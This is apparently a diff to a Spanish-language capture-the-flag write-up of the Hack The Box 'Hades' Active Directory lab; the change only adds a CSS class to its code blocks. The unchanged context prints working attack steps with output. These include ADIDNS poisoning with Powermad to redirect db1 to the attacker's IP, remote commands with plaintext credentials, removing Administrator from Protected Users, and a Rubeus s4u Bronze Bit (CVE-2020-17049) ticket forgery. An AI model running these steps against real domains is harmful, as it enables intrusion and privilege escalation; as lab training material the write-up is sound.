 <code><span class="p">PS C:\Program Files\Wireshark> </span><span class="am">.\tshark.exe </span><span class="c1">-i </span><span class="p">Ethernet0 </span><span class="c1">-w </span><span class="p">C:\ProgramData\capture.pcap  
 Capturing on 'Ethernet0'
 </span><span class="ro">^C</span><span class="p">
@@ -1785,7 +1784,7 @@ PS C:\Program Files\Wireshark></span>
 <a href="/endgames/hades/12.png" target="_blank"><div><p><img src="/endgames/hades/12.png"></p></div></a>
 
 <p class="plain-text">Esperando poder capturar algun <code class="language-plaintext highlighter-rouge">trafico</code> con algun tipo de <code class="language-plaintext highlighter-rouge">autenticacion</code> iniciaremos subiendo nuevamente el modulo de <code class="language-plaintext highlighter-rouge">Powermad.ps1</code> e importandolo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\remote_user.HTB\Documents> </span><span class="am">upload </span><span class="p">Powermad.ps1
 </span><span class="az">
 Info: Uploading Powermad.ps1 to C:\Users\remote_user.HTB\Documents\Powermad.ps1  
@@ -1799,7 +1798,7 @@ PS C:\Users\remote_user.HTB\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Los usuarios <code class="language-plaintext highlighter-rouge">autenticados</code> pueden modificar el <code class="language-plaintext highlighter-rouge">dns</code>, definimos las <code class="language-plaintext highlighter-rouge">credenciales</code> de <code class="language-plaintext highlighter-rouge">remote_user</code> y hacemos que al apuntar a <code class="language-plaintext highlighter-rouge">db1</code> apunte a nuestra <code class="language-plaintext highlighter-rouge">ip</code> de la vpn</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\remote_user.HTB\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'FZg28$dJe*Hx7c' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\remote_user.HTB\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'htb.local\remote_user'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)
 PS C:\Users\remote_user.HTB\Documents> </span><span class="am">New-ADIDNSNode </span><span class="c1">-Node </span><span class="p">db1 </span><span class="c1">-Data </span><span class="p">10.10.14.10 </span><span class="c1">-DomainController </span><span class="p">dc1.htb.local </span><span class="c1">-Domain </span><span class="p">htb.local </span><span class="c1">-Zone </span><span class="p">htb.local </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Forest </span><span class="p">htb.local  
@@ -1807,7 +1806,7 @@ PS C:\Users\remote_user.HTB\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora podemos comprobar que <code class="language-plaintext highlighter-rouge">db1.htb.local</code> apunta a nuestra direccion <code class="language-plaintext highlighter-rouge">ip</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\remote_user.HTB\Documents> </span><span class="am">nslookup </span><span class="p">db1 192.168.3.203  
 
 DNS request timed out.
@@ -1891,7 +1890,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Hay varias formas de ejecutar <code class="language-plaintext highlighter-rouge">comandos</code> en el <code class="language-plaintext highlighter-rouge">DC</code>, una de ellas es simplemente definiendo las <code class="language-plaintext highlighter-rouge">credenciales</code> y ejecutar comandos con <code class="language-plaintext highlighter-rouge">Invoke-Command</code> hacia <code class="language-plaintext highlighter-rouge">DC1</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'Myp@ssw0rd' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\Administrator\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'htb.local\Administrator'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
 PS C:\Users\Administrator\Documents> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">dc1 </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command</span><span class="p"> { </span><span class="am">whoami</span><span class="p"> }
@@ -1968,7 +1967,7 @@ C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para eliminar la <code class="language-plaintext highlighter-rouge">restriccion</code> de <code class="language-plaintext highlighter-rouge">smb</code> basta con eliminar al usuario <code class="language-plaintext highlighter-rouge">Administrator</code> del grupo global <code class="language-plaintext highlighter-rouge">Protected Users</code> haciendo uso del comando <code class="language-plaintext highlighter-rouge">net group /del</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32> </span><span class="am">net </span><span class="p">group </span><span class="az">"Protected Users" </span><span class="p">Administrator /del  
 The command completed successfully.
 
@@ -2002,7 +2001,7 @@ PS C:\Users\Administrator.HTB\Documents></span>
 <h4 class="post-title">CVE-2020-17049 - WEB Administrator</h4><br>
 
 <p class="plain-text">En el ataque de <code class="language-plaintext highlighter-rouge">GenericAll</code> hacia el equipo <code class="language-plaintext highlighter-rouge">WEB</code> habiamos visto que no nos dejaba generar el <code class="language-plaintext highlighter-rouge">ticket</code> suplantando al usuario <code class="language-plaintext highlighter-rouge">Administrator</code> y lo haciamos como <code class="language-plaintext highlighter-rouge">lee</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">.\Rubeus.exe </span><span class="p">s4u /user:attackersystem$ /rc4:32ED87BDB5FDC5E9CBA88547376818D4 /impersonateuser:Administrator /msdsspn:cifs/web.htb.local /domain:htb.local /ptt /nowrap
 
    ______        _                      
@@ -2046,7 +2045,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Hay un metodo alternativo que es aprovechando el <a href="https://www.netspi.com/blog/technical/network-penetration-testing/cve-2020-17049-kerberos-bronze-bit-theory/">CVE-2020-17049</a> o <code class="language-plaintext highlighter-rouge">Bronze Bit</code> Attack que nos permite falsiciar el <code class="language-plaintext highlighter-rouge">ticket</code> cuando somos un usuario de <code class="language-plaintext highlighter-rouge">servicio</code>, por suerte <code class="language-plaintext highlighter-rouge">Rubeus</code> tiene contemplado esto con solo el parametro <code class="language-plaintext highlighter-rouge">/bronzebit</code>, con esto nos genera el <code class="language-plaintext highlighter-rouge">ticket</code> suplantando al usuario <code class="language-plaintext highlighter-rouge">Administrator</code> sin problemas</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">.\Rubeus.exe </span><span class="p">s4u /user:attackersystem$ /rc4:32ED87BDB5FDC5E9CBA88547376818D4 /impersonateuser:Administrator /msdsspn:cifs/web.htb.local /domain:htb.local /ptt /nowrap /bronzebit
 
    ______        _                       
@@ -2096,7 +2095,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Con el ticket importado podemos leer la <code class="language-plaintext highlighter-rouge">flag</code> en <code class="language-plaintext highlighter-rouge">web.htb.local</code> en el recurso <code class="language-plaintext highlighter-rouge">C$</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">type </span><span class="p">\\web.htb.local\C$\Users\Administrator\Desktop\flag.txt  
 HADES{Why_llmnr_wh3n_y0u_got_adidns}
 PS C:\Users\Administrator\Documents></span>
